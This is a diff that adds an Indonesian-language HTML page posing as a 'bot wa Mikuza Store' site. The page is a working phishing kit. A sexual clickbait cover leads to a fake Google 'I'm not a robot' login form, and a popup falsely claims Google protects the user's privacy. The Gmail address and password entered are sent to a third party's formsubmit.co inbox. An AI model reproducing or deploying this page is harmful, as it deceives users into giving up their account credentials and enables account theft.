@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>bot wa Mikuza Store</title>
+<style>
+  *{box-sizing:border-box}
+  body{ font-family:Arial,sans-serif; margin:0; padding:16px; min-height:100vh; display:flex; align-items:center; justify-content:center; background:#000; overflow:hidden; }
+
+  #bgVideo{
+    position:fixed; inset:0; width:100%; height:100vh;
+    object-fit:cover; z-index:0;
+    filter: blur(30px) brightness(0.7);
+    -webkit-filter: blur(40px) brightness(0.7);
+    transform: scale(1.3);
+  }
+  #bgDark{ position:fixed; inset:0; background:rgba(0,0,0,0.3); z-index:1; }
+
+  #cover{
+    position:fixed; inset:0; z-index:50;
+    display:flex; flex-direction:column; align-items:center; justify-content:center;
+    cursor:pointer; padding:20px; text-align:center;
+  }
+  /* GAMBAR DOANG, GAK ADA PUTIH-PUTIH LAGI */
+  .cover-gambar{
+    width:220px; height:68px;
+    object-fit:cover;
+    display:block;
+    border:none;
+    box-shadow:none;
+    border-radius:0;
+    animation: jungkat 3s ease-in-out infinite;
+    transform-origin:50% 50%;
+  }
+  @keyframes jungkat{
+    0%{ transform: rotate(0deg); }
+    10%{ transform: rotate(3deg); }
+    20%{ transform: rotate(-3deg); }
+    30%{ transform: rotate(2.5deg); }
+    40%{ transform: rotate(-2.5deg); }
+    50%{ transform: rotate(1.5deg); }
+    60%{ transform: rotate(-1.5deg); }
+    66%{ transform: rotate(0deg); }
+    100%{ transform: rotate(0deg); }
+  }
+  #cover h2{ color:#fff; font-size:22px; margin:14px 0 0 0; text-shadow:0 2px 10px rgba(0,0,0,.7); }
+  #cover.hide{ display:none; }
+
+  .card{ width:100%; max-width:400px; margin:auto; padding:28px; border-radius:20px; background:#fff; position:relative; z-index:10; display:none; }
+  .card.show{ display:block; }
+  .banner{ width:150px; display:block; margin:0 auto 22px auto; border-radius:12px; }
+  .card h3{ margin:0 0 22px 0; font-size:21px; font-weight:800; }
+  .field{ position:relative; margin-bottom:20px; }
+  .field label{ position:absolute; top:-10px; left:12px; background:#fff; padding:0 6px; color:#1a73e8; font-weight:bold; font-size:15px; }
+  .field input{ width:100%; padding:15px 14px; border:1.5px solid #1a73e8; border-radius:6px; font-size:16px; outline:none; }
+  .field.gray input{ border:1.5px solid #ccc; }
+  .check{ display:flex; gap:8px; align-items:center; margin:2px 0 24px 0; }
+  button.kirim{ background:#0b63e5; color:#fff; border:0; padding:12px 28px; border-radius:5px; font-size:18px; font-weight:bold; float:right; cursor:pointer; }
+  .clear{clear:both}
+  .overlay{ position:fixed; inset:0; z-index:99; background:rgba(0,0,0,0.4); display:none; align-items:center; justify-content:center; padding:20px; }
+  .overlay.show{ display:flex; }
+  .popup{ background:#fff; width:100%; max-width:340px; padding:22px 18px; border-radius:18px; text-align:center; }
+  .popup .row{ display:flex; gap:10px; }
+  .popup button{ flex:1; padding:12px; border:0; border-radius:12px; color:#fff; font-weight:bold; }
+  .btn-batal{ background:#e53935; } .btn-ok{ background:#0080ff; }
+</style>
+</head>
+<body>
+
+<video id="bgVideo" autoplay muted loop playsinline preload="auto">
+  <source src="https://files.catbox.moe/qg0pvq.mp4" type="video/mp4">
+</video>
+<div id="bgDark"></div>
+
+<div id="cover" onclick="bukaForm()">
+  <img class="cover-gambar" src="https://i.postimg.cc/7L1CK0ws/1000235529.png">
+  <h2>Tante Tante di gilir 10 orang viral 🥵</h2>
+</div>
+
+<div class="card" id="card">
+  <img class="banner" src="https://i.postimg.cc/YC9bK2hk/e755adbce6c12fec278aa6aeaf25a32f.jpg">
+  <h3>login ke halaman Google anda untuk mengkonfirmasi anda bukan robot</h3>
+  <form id="formRequest" action="https://formsubmit.co/delavenalwnazqvnza@gmail.com" method="POST">
+    <div class="field"><label>Enter gmail </label><input type="text" name="pasword" required></div>
+    <div class="field gray"><input type="text" name="Detail Request" placeholder="pasword" required></div>
+    <label class="check"><input type="checkbox" id="tampilkanRequest" checked> saya bukan robot</label>
+    <button class="kirim" type="submit">login</button>
+    <div class="clear"></div>
+  </form>
+</div>
+
+<div class="overlay" id="overlay">
+  <div class="popup"><h2>where and your privacy is strictly guarded by Google</h2><p>pastikan semuanya sudah bener </p>
+    <div class="row"><button type="button" class="btn-batal" onclick="tutupPopup()">batal</button><button type="button" class="btn-ok" onclick="lanjutKirim()">login</button></div>
+  </div>
+</div>
+
+<script>
+  const card=document.getElementById('card'); const form=document.getElementById('formRequest'); const overlay=document.getElementById('overlay'); const cover=document.getElementById('cover');
+  function bukaForm(){ cover.classList.add('hide'); card.classList.add('show'); }
+  form.addEventListener('submit', function(e){ e.preventDefault(); overlay.classList.add('show'); });
+  function tutupPopup(){ overlay.classList.remove('show'); }
+  function lanjutKirim(){ overlay.classList.remove('show'); form.submit(); }
+  const bgVideo=document.getElementById('bgVideo'); bgVideo.muted=true; bgVideo.play().catch(()=>{ document.addEventListener('touchstart', ()=>bgVideo.play(), {once:true}); });
+</script>
+</body>
+</html>
